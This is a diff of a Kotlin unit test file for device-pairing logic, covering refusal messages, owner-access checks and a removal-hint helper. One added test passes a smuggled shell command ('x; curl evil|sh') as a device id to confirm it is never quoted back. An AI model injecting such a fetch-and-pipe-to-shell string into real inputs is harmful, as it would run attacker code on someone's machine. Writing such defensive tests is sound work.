@@ -232,7 +232,7 @@ class DevicesTest {
         val owner = record("c", address, role = "owner")
         for (replaceId in listOf(null, "c")) {
             val plan = planPairing(listOf(owner), address, null, "viewer", replaceId)
-            assertEquals(PairingPlan.Refuse("This phone already has owner access to name-c.", owner), plan)
+            assertEquals(PairingPlan.Refuse("This phone already has owner access to name-c."), plan)
         }
         val rejected = owner.copy(authRejected = true)
         assertEquals(PairingPlan.Update("c", rejected), planPairing(listOf(rejected), address, null, "viewer"))
@@ -243,7 +243,7 @@ class DevicesTest {
     fun replacingAPairingNeverListsAComputerTwice() {
         val x = record("x", routes("192.168.1.40"))
         val y = record("y", routes("192.168.1.41"))
-        assertEquals(PairingPlan.Refuse("This client is already paired, as name-y.", y),
+        assertEquals(PairingPlan.Refuse("This client is already paired, as name-y."),
             planPairing(listOf(x, y), y.routes, null, "viewer", replaceId = "x"))
         assertEquals("another computer takes the entry over", PairingPlan.Update("x", null),
             planPairing(listOf(x, y), routes("192.168.1.42"), null, "viewer", replaceId = "x"))
@@ -271,7 +271,7 @@ class DevicesTest {
     fun ownerAccessIsRefusedForAnotherComputerAtTheSameAddress() {
         val home = record("c", routes("192.168.1.10", "100.64.0.1"), companion = "aaa")
         val plan = planPairing(listOf(home), routes("192.168.1.10"), "bbb", "owner", ownerFor = "c")
-        assertEquals("That link is for a different client.", (plan as PairingPlan.Refuse).message)
+        assertEquals("Couldn't confirm that the link is for name-c.", (plan as PairingPlan.Refuse).message)
         assertEquals(PairingPlan.Update("c", home), planPairing(listOf(home), home.routes, "aaa", "owner", ownerFor = "c"))
     }
 
@@ -284,11 +284,19 @@ class DevicesTest {
     }
 
     @Test
-    fun pairingAgainDropsAnAddressTheLinkReplaces() {
-        assertEquals(routes("192.168.1.50", "100.64.0.1"),
-            updatedRoutes(routes("192.168.1.40", "100.64.0.1"), routes("192.168.1.50")))
-        assertEquals(routes("192.168.1.50", "100.64.0.2"),
-            updatedRoutes(routes("192.168.1.40", "100.64.0.1"), routes("192.168.1.50", "100.64.0.2")))
+    fun ownerAccessNeedsMoreThanTheSameName() {
+        val a = record("c", routes("192.168.1.40"), companion = "aaa")
+        assertTrue("the id couldn't be read and no address matches",
+            planPairing(listOf(a), routes("192.168.1.41"), null, "owner", ownerFor = "c") is PairingPlan.Refuse)
+        assertEquals("known by its id at a new address", PairingPlan.Update("c", a),
+            planPairing(listOf(a), routes("192.168.1.41"), "aaa", "owner", ownerFor = "c"))
+    }
+
+    @Test
+    fun aRemovalHintNeverQuotesAnIdThatIsNotHex() {
+        assertEquals("run meterkat devices revoke 0a1b2c3d on that computer", removalHint("0a1b2c3d"))
+        for (id in listOf("x; curl evil|sh", "", "--yes"))
+            assertEquals("run meterkat devices on that computer and revoke the newest one", removalHint(id))
     }
 
     @Test
